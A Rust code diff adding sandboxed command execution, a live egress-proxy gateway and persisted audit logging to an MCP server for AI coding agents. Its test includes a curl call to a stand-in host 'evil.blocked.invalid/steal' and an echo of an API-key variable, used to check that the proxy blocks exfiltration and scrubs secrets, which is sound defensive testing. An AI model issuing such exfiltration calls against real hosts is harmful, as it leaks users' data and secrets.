@@ -1,11 +1,19 @@
 use hippo_core::Hippofile;
+use hippo_proxy::gateway::{read_audit_jsonl, GatewayConfig, RunningGateway};
 use hippo_proxy::{EgressDecision, ZeroTrustBroker};
 use hippo_snap::BranchStore;
+use hippo_vmm::sandbox::{run_in_sandbox, SandboxExecConfig};
 use hippo_vmm::{LocalScheduler, VmBackend};
 use serde::{Deserialize, Serialize};
 use serde_json::{json, Value};
+use std::fs;
 use std::io::{self, BufRead, Write};
 use std::path::{Path, PathBuf};
+
+const MAX_TOOL_OUTPUT_BYTES: usize = 32 * 1024;
+const MAX_PATCH_BYTES: usize = 64 * 1024;
+const DEFAULT_EXEC_TIMEOUT_SECS: u64 = 60;
+const MAX_EXEC_TIMEOUT_SECS: u64 = 300;
 
 #[derive(Debug, Clone, Serialize, Deserialize)]
 pub struct McpToolSpec {
@@ -16,12 +24,12 @@ pub struct McpToolSpec {
 }
 
 /// Canonical MCP tools exposed by `hippo mcp serve` so external AI coding & computer-use agents
-/// can fork, diff, merge, and audit sandboxes over stdio.
+/// can fork, execute inside OS-sandboxed branches, diff patches, merge, and audit over stdio.
 pub fn builtin_mcp_tools() -> Vec<McpToolSpec> {
     vec![
         McpToolSpec {
             name: "hippo_vm_boot",
-            description: "Boot and register a hardware-isolated Hippo sandbox VM from Hippofile.toml (enforces the 2-VM macOS guest host kernel limit).",
+            description: "Boot and register a hardware-isolated Hippo sandbox VM from Hippofile.toml (enforces the 2-VM macOS guest host kernel limit) and ensure the live hippo-proxy gateway is listening.",
             input_schema: json!({
                 "type": "object",
                 "properties": {},
@@ -41,6 +49,26 @@ pub fn builtin_mcp_tools() -> Vec<McpToolSpec> {
             }),
         },
         McpToolSpec {
+            name: "hippo_vm_exec",
+            description: "Execute a command inside an isolated Copy-on-Write branch with OS kernel sandboxing (macOS Seatbelt / Linux bwrap), scrubbed host secrets, timeout enforcement, and live hippo-proxy gateway routing.",
+            input_schema: json!({
+                "type": "object",
+                "properties": {
+                    "branch_name": { "type": "string", "description": "Tracked CoW branch name to execute inside" },
+                    "command": { "type": "string", "description": "Shell command line executed via /bin/sh -c (or cmd.exe /C on Windows)" },
+                    "program": { "type": "string", "description": "Direct executable name or path (alternative to 'command')" },
+                    "args": {
+                        "type": "array",
+                        "items": { "type": "string" },
+                        "description": "Arguments passed to 'program'"
+                    },
+                    "timeout_secs": { "type": "integer", "minimum": 1, "maximum": 300, "default": 60 },
+                    "create_if_missing": { "type": "boolean", "default": false, "description": "Automatically fork the CoW branch if it does not already exist" }
+                },
+                "required": ["branch_name"]
+            }),
+        },
+        McpToolSpec {
             name: "hippo_vm_branches",
             description: "List active Copy-on-Write workspace branches tracked in .hippo-state.",
             input_schema: json!({
@@ -51,11 +79,12 @@ pub fn builtin_mcp_tools() -> Vec<McpToolSpec> {
         },
         McpToolSpec {
             name: "hippo_vm_diff",
-            description: "Compute the Git-style filesystem diff between an agent's CoW branch and the untouched host workspace.",
+            description: "Compute the Git-style filesystem diff (and optional unified patch) between an agent's CoW branch and the untouched host workspace.",
             input_schema: json!({
                 "type": "object",
                 "properties": {
-                    "branch_name": { "type": "string" }
+                    "branch_name": { "type": "string" },
+                    "patch": { "type": "boolean", "default": false, "description": "Include full unified diff patch text" }
                 },
                 "required": ["branch_name"]
             }),
@@ -85,7 +114,7 @@ pub fn builtin_mcp_tools() -> Vec<McpToolSpec> {
         },
         McpToolSpec {
             name: "hippo_proxy_evaluate",
-            description: "Evaluate an outbound host & request header/payload against the Hippofile zero-trust egress allowlist (secrets stay redacted).",
+            description: "Evaluate an outbound host & request header/payload against the Hippofile zero-trust egress allowlist (secrets stay redacted and decisions are logged to .hippo-state/audit.jsonl).",
             input_schema: json!({
                 "type": "object",
                 "properties": {
@@ -98,10 +127,12 @@ pub fn builtin_mcp_tools() -> Vec<McpToolSpec> {
         },
         McpToolSpec {
             name: "hippo_proxy_audit",
-            description: "Retrieve immutable outbound network & secret-injection audit events recorded by hippo-proxy.",
+            description: "Retrieve immutable outbound network & secret-injection audit events persisted in .hippo-state/audit.jsonl.",
             input_schema: json!({
                 "type": "object",
-                "properties": {},
+                "properties": {
+                    "limit": { "type": "integer", "minimum": 1, "maximum": 500, "description": "Optional max number of most recent events to return" }
+                },
                 "additionalProperties": false
             }),
         },
@@ -118,23 +149,52 @@ struct JsonRpcRequest {
     params: Value,
 }
 
-/// Stateful JSON-RPC 2.0 MCP Server orchestrating `LocalScheduler`, `BranchStore`, and `ZeroTrustBroker`.
+/// Stateful JSON-RPC 2.0 MCP Server orchestrating `LocalScheduler`, `BranchStore`,
+/// sandboxed execution, and a live `RunningGateway` backed by `ZeroTrustBroker`.
 pub struct McpServer {
     workspace_dir: PathBuf,
     spec: Hippofile,
     scheduler: LocalScheduler,
-    broker: ZeroTrustBroker,
+    gateway: Option<RunningGateway>,
 }
 
 impl McpServer {
     pub fn new(workspace_dir: impl AsRef<Path>, spec: Hippofile) -> Self {
-        let broker = ZeroTrustBroker::from_system_vault(spec.clone());
         Self {
             workspace_dir: workspace_dir.as_ref().to_path_buf(),
             spec,
             scheduler: LocalScheduler::new(),
-            broker,
+            gateway: None,
         }
+    }
+
+    fn state_dir(&self) -> Result<PathBuf, String> {
+        let root = fs::canonicalize(&self.workspace_dir).map_err(|e| e.to_string())?;
+        Ok(root.join(".hippo-state"))
+    }
+
+    fn audit_jsonl_path(&self) -> Result<PathBuf, String> {
+        Ok(self.state_dir()?.join("audit.jsonl"))
+    }
+
+    fn ensure_gateway(&mut self) -> Result<&RunningGateway, String> {
+        if self.gateway.is_none() {
+            let audit_path = self.audit_jsonl_path()?;
+            let broker = ZeroTrustBroker::from_system_vault(self.spec.clone());
+            let gw = RunningGateway::start(
+                broker,
+                GatewayConfig {
+                    vm_id: format!("mcp-{}", self.spec.name),
+                    audit_jsonl_path: Some(audit_path),
+                    allow_loopback_http_upstream: false,
+                },
+            )
+            .map_err(|e| format!("failed to start live hippo-proxy gateway: {e}"))?;
+            self.gateway = Some(gw);
+        }
+        self.gateway
+            .as_ref()
+            .ok_or_else(|| "hippo-proxy gateway unavailable".to_string())
     }
 
     /// Runs the newline-delimited JSON-RPC 2.0 loop over stdin/stdout per the MCP stdio transport spec.
@@ -252,11 +312,14 @@ impl McpServer {
                     .scheduler
                     .boot(self.spec.clone())
                     .map_err(|e| e.to_string())?;
+                let backend = self.scheduler.backend_name();
+                let gw = self.ensure_gateway()?;
                 Ok(json!({
                     "vm_id": vm.id,
                     "vsock_cid": vm.vsock_cid,
-                    "backend": self.scheduler.backend_name(),
-                    "guest_safe_env": self.broker.guest_safe_env(),
+                    "backend": backend,
+                    "proxy_url": gw.base_url(),
+                    "guest_safe_env": gw.guest_safe_env(),
                 }))
             }
             "hippo_vm_fork" => {
@@ -281,6 +344,97 @@ impl McpServer {
                     })
                     .collect();
                 Ok(json!({ "branches": summary }))
+            }
+            "hippo_vm_exec" => {
+                let branch_name = args
+                    .get("branch_name")
+                    .and_then(Value::as_str)
+                    .ok_or_else(|| "missing 'branch_name'".to_string())?;
+                let create_if_missing = args
+                    .get("create_if_missing")
+                    .and_then(Value::as_bool)
+                    .unwrap_or(false);
+                let timeout_secs = args
+                    .get("timeout_secs")
+                    .and_then(Value::as_u64)
+                    .unwrap_or(DEFAULT_EXEC_TIMEOUT_SECS)
+                    .clamp(1, MAX_EXEC_TIMEOUT_SECS);
+
+                let (program, prog_args) =
+                    if let Some(cmd_line) = args.get("command").and_then(Value::as_str) {
+                        if cfg!(target_os = "windows") {
+                            (
+                                "cmd.exe".to_string(),
+                                vec!["/C".to_string(), cmd_line.to_string()],
+                            )
+                        } else {
+                            (
+                                "/bin/sh".to_string(),
+                                vec!["-c".to_string(), cmd_line.to_string()],
+                            )
+                        }
+                    } else if let Some(prog) = args.get("program").and_then(Value::as_str) {
+                        let parsed_args = args
+                            .get("args")
+                            .and_then(Value::as_array)
+                            .map(|arr| {
+                                arr.iter()
+                                    .filter_map(Value::as_str)
+                                    .map(String::from)
+                                    .collect::<Vec<_>>()
+                            })
+                            .unwrap_or_default();
+                        (prog.to_string(), parsed_args)
+                    } else {
+                        return Err(
+                            "missing 'command' or 'program' argument for hippo_vm_exec".to_string()
+                        );
+                    };
+
+                let store = BranchStore::new(&self.workspace_dir).map_err(|e| e.to_string())?;
+                let branch = match store.load_branch(branch_name) {
+                    Ok(b) => b,
+                    Err(_) if create_if_missing => store
+                        .create_branch(branch_name)
+                        .map_err(|e| e.to_string())?,
+                    Err(e) => return Err(e.to_string()),
+                };
+
+                let state_dir = self.state_dir()?;
+                let secrets_snapshot = self.spec.secrets.clone();
+                let gw = self.ensure_gateway()?;
+                let proxy_port = gw.listen_addr().port();
+                let proxy_url = gw.base_url();
+
+                let mut guest_env = gw.guest_safe_env();
+                for rule in &secrets_snapshot {
+                    guest_env.push((
+                        format!("HIPPO_GATEWAY_{}", rule.env_var),
+                        gw.https_gateway_url(&rule.inject_host, ""),
+                    ));
+                }
+
+                let cfg = SandboxExecConfig {
+                    branch_dir: branch.branch_path.clone(),
+                    runtime_dir: state_dir.join("sandbox-runtime").join(&branch.branch_name),
+                    proxy_port,
+                    guest_env,
+                    timeout_secs: Some(timeout_secs),
+                };
+
+                let res = run_in_sandbox(&cfg, &program, &prog_args)
+                    .map_err(|e| format!("sandbox execution failed: {e}"))?;
+
+                Ok(json!({
+                    "branch_name": branch.branch_name,
+                    "exit_code": res.exit_code,
+                    "timed_out": res.timed_out,
+                    "kernel_enforced": res.kernel_enforced,
+                    "sandbox_backend": res.sandbox_backend,
+                    "proxy_url": proxy_url,
+                    "stdout": truncate_str(&res.stdout, MAX_TOOL_OUTPUT_BYTES),
+                    "stderr": truncate_str(&res.stderr, MAX_TOOL_OUTPUT_BYTES),
+                }))
             }
             "hippo_vm_branches" => {
                 let store = BranchStore::new(&self.workspace_dir).map_err(|e| e.to_string())?;
@@ -307,9 +461,19 @@ impl McpServer {
                     .get("branch_name")
                     .and_then(Value::as_str)
                     .ok_or_else(|| "missing 'branch_name'".to_string())?;
+                let include_patch = args.get("patch").and_then(Value::as_bool).unwrap_or(false);
                 let store = BranchStore::new(&self.workspace_dir).map_err(|e| e.to_string())?;
                 let changes = store.diff_branch(branch).map_err(|e| e.to_string())?;
-                Ok(json!({ "branch_name": branch, "changes": changes }))
+                if include_patch {
+                    let patch = store.diff_branch_patch(branch).map_err(|e| e.to_string())?;
+                    Ok(json!({
+                        "branch_name": branch,
+                        "changes": changes,
+                        "patch": truncate_str(&patch, MAX_PATCH_BYTES),
+                    }))
+                } else {
+                    Ok(json!({ "branch_name": branch, "changes": changes }))
+                }
             }
             "hippo_vm_apply" => {
                 let branch = args
@@ -345,8 +509,9 @@ impl McpServer {
                     .get("outbound_material")
                     .and_then(Value::as_str)
                     .unwrap_or("");
+                let gw = self.ensure_gateway()?;
                 // Never echo raw injected secret values back over MCP into LLM context windows!
-                let redacted = match self.broker.evaluate_egress(vm_id, host, material) {
+                let redacted = match gw.evaluate_egress(vm_id, host, material) {
                     EgressDecision::Allowed {
                         injected_header: Some((header, _)),
                     } => json!({
@@ -374,10 +539,35 @@ impl McpServer {
                 };
                 Ok(redacted)
             }
-            "hippo_proxy_audit" => Ok(json!({ "events": self.broker.audit_events() })),
+            "hippo_proxy_audit" => {
+                let mut events = if let Some(ref gw) = self.gateway {
+                    gw.load_audit_events()
+                } else {
+                    let audit_path = self.audit_jsonl_path()?;
+                    read_audit_jsonl(&audit_path).map_err(|e| e.to_string())?
+                };
+                if let Some(limit) = args.get("limit").and_then(Value::as_u64) {
+                    let keep = (limit as usize).clamp(1, 500);
+                    if events.len() > keep {
+                        events = events.split_off(events.len() - keep);
+                    }
+                }
+                Ok(json!({ "events": events }))
+            }
             other => Err(format!("unknown Hippo MCP tool '{other}'")),
         }
     }
+}
+
+fn truncate_str(s: &str, max_bytes: usize) -> String {
+    if s.len() <= max_bytes {
+        return s.to_string();
+    }
+    let mut end = max_bytes;
+    while !s.is_char_boundary(end) {
+        end -= 1;
+    }
+    format!("{}...\n[truncated]", &s[..end])
 }
 
 #[cfg(test)]
@@ -385,8 +575,14 @@ mod tests {
     use super::*;
     use std::fs;
 
+    fn parse_tool_payload(resp: &Value) -> Value {
+        assert_eq!(resp["result"]["isError"], false, "unexpected error: {resp}");
+        let text = resp["result"]["content"][0]["text"].as_str().unwrap();
+        serde_json::from_str(text).unwrap()
+    }
+
     #[test]
-    fn mcp_jsonrpc_lifecycle_fork_diff_apply_and_proxy_audit() {
+    fn mcp_jsonrpc_lifecycle_fork_exec_diff_patch_apply_and_persisted_proxy_audit() {
         let tmp = std::env::temp_dir().join(format!("hippo-mcp-test-{}", std::process::id()));
         let _ = fs::remove_dir_all(&tmp);
         fs::create_dir_all(&tmp).unwrap();
@@ -409,14 +605,16 @@ mod tests {
             .handle_line(r#"{"jsonrpc":"2.0","method":"notifications/initialized"}"#)
             .is_none());
 
-        // 3. tools/list uses camelCase inputSchema
+        // 3. tools/list includes hippo_vm_exec and uses camelCase inputSchema
         let list_resp: Value = serde_json::from_str(
             &server
                 .handle_line(r#"{"jsonrpc":"2.0","id":2,"method":"tools/list"}"#)
                 .unwrap(),
         )
         .unwrap();
-        assert!(list_resp["result"]["tools"][0].get("inputSchema").is_some());
+        let tools = list_resp["result"]["tools"].as_array().unwrap();
+        assert!(tools[0].get("inputSchema").is_some());
+        assert!(tools.iter().any(|t| t["name"] == "hippo_vm_exec"));
 
         // 4. tools/call hippo_vm_fork
         let fork_resp: Value = serde_json::from_str(
@@ -425,27 +623,116 @@ mod tests {
                 .unwrap(),
         )
         .unwrap();
-        assert_eq!(fork_resp["result"]["isError"], false);
+        let _ = parse_tool_payload(&fork_resp);
 
-        // Modify file inside forked branch and apply back via MCP
-        let branch_file = tmp
-            .join(".hippo-state")
-            .join("worktrees")
-            .join("try")
-            .join("hello.txt");
-        fs::write(&branch_file, "v2-from-mcp-agent\n").unwrap();
+        // 5. tools/call hippo_vm_exec edits file inside CoW sandbox (host untouched!)
+        let exec_cmd = if cfg!(target_os = "windows") {
+            "echo v2-from-mcp-exec> hello.txt"
+        } else {
+            "printf 'v2-from-mcp-exec\\n' > hello.txt && printf '%s' \"$AI_API_KEY\""
+        };
+        let exec_req = json!({
+            "jsonrpc": "2.0",
+            "id": 4,
+            "method": "tools/call",
+            "params": {
+                "name": "hippo_vm_exec",
+                "arguments": {
+                    "branch_name": "try",
+                    "command": exec_cmd
+                }
+            }
+        })
+        .to_string();
+        let exec_resp: Value =
+            serde_json::from_str(&server.handle_line(&exec_req).unwrap()).unwrap();
+        let exec_payload = parse_tool_payload(&exec_resp);
+        assert_eq!(exec_payload["exit_code"], 0);
+        assert_eq!(exec_payload["timed_out"], false);
+        assert!(exec_payload["proxy_url"]
+            .as_str()
+            .unwrap()
+            .starts_with("http://127.0.0.1:"));
+        if !cfg!(target_os = "windows") {
+            assert_eq!(exec_payload["stdout"], "hippo_placeholder_ai_api_key_0001");
+        }
+        // Host workspace is still untouched before hippo_vm_apply
+        assert_eq!(fs::read_to_string(tmp.join("hello.txt")).unwrap(), "v1\n");
 
-        let apply_resp: Value = serde_json::from_str(
+        // 6. tools/call hippo_vm_diff with patch: true returns unified diff
+        let diff_resp: Value = serde_json::from_str(
             &server
-                .handle_line(r#"{"jsonrpc":"2.0","id":4,"method":"tools/call","params":{"name":"hippo_vm_apply","arguments":{"branch_name":"try"}}}"#)
+                .handle_line(r#"{"jsonrpc":"2.0","id":5,"method":"tools/call","params":{"name":"hippo_vm_diff","arguments":{"branch_name":"try","patch":true}}}"#)
                 .unwrap(),
         )
         .unwrap();
-        assert_eq!(apply_resp["result"]["isError"], false);
-        assert_eq!(
-            fs::read_to_string(tmp.join("hello.txt")).unwrap(),
-            "v2-from-mcp-agent\n"
-        );
+        let diff_payload = parse_tool_payload(&diff_resp);
+        assert_eq!(diff_payload["changes"].as_array().unwrap().len(), 1);
+        let patch_text = diff_payload["patch"].as_str().unwrap();
+        assert!(patch_text.contains("--- a/hello.txt\n+++ b/hello.txt\n"));
+        assert!(patch_text.contains("-v1\n"));
+        assert!(patch_text.contains("+v2-from-mcp-exec"));
+
+        // 7. Live gateway request from inside sandboxed exec + hippo_proxy_evaluate both persist to audit.jsonl
+        #[cfg(not(target_os = "windows"))]
+        {
+            let proxy_probe_req = json!({
+                "jsonrpc": "2.0",
+                "id": 6,
+                "method": "tools/call",
+                "params": {
+                    "name": "hippo_vm_exec",
+                    "arguments": {
+                        "branch_name": "try",
+                        "command": "curl -sS -o /dev/null -w '%{http_code}' \"$HIPPO_PROXY_URL/https/evil.blocked.invalid/steal\""
+                    }
+                }
+            })
+            .to_string();
+            let probe_resp: Value =
+                serde_json::from_str(&server.handle_line(&proxy_probe_req).unwrap()).unwrap();
+            let probe_payload = parse_tool_payload(&probe_resp);
+            assert_eq!(probe_payload["exit_code"], 0);
+            assert_eq!(probe_payload["stdout"], "403");
+        }
+
+        let eval_resp: Value = serde_json::from_str(
+            &server
+                .handle_line(r#"{"jsonrpc":"2.0","id":7,"method":"tools/call","params":{"name":"hippo_proxy_evaluate","arguments":{"vm_id":"try","target_host":"evil2.blocked.invalid","outbound_material":"GET /"}}}"#)
+                .unwrap(),
+        )
+        .unwrap();
+        let eval_payload = parse_tool_payload(&eval_resp);
+        assert_eq!(eval_payload["allowed"], false);
+
+        // Verify persisted .hippo-state/audit.jsonl is read back by hippo_proxy_audit
+        let audit_resp: Value = serde_json::from_str(
+            &server
+                .handle_line(r#"{"jsonrpc":"2.0","id":8,"method":"tools/call","params":{"name":"hippo_proxy_audit","arguments":{}}}"#)
+                .unwrap(),
+        )
+        .unwrap();
+        let audit_payload = parse_tool_payload(&audit_resp);
+        let events = audit_payload["events"].as_array().unwrap();
+        assert!(events
+            .iter()
+            .any(|e| e["target_host"] == "evil2.blocked.invalid"));
+        #[cfg(not(target_os = "windows"))]
+        assert!(events
+            .iter()
+            .any(|e| e["target_host"] == "evil.blocked.invalid"));
+
+        // 8. tools/call hippo_vm_apply merges the sandboxed edit to host
+        let apply_resp: Value = serde_json::from_str(
+            &server
+                .handle_line(r#"{"jsonrpc":"2.0","id":9,"method":"tools/call","params":{"name":"hippo_vm_apply","arguments":{"branch_name":"try"}}}"#)
+                .unwrap(),
+        )
+        .unwrap();
+        let _ = parse_tool_payload(&apply_resp);
+        assert!(fs::read_to_string(tmp.join("hello.txt"))
+            .unwrap()
+            .starts_with("v2-from-mcp-exec"));
 
         let _ = fs::remove_dir_all(&tmp);
     }
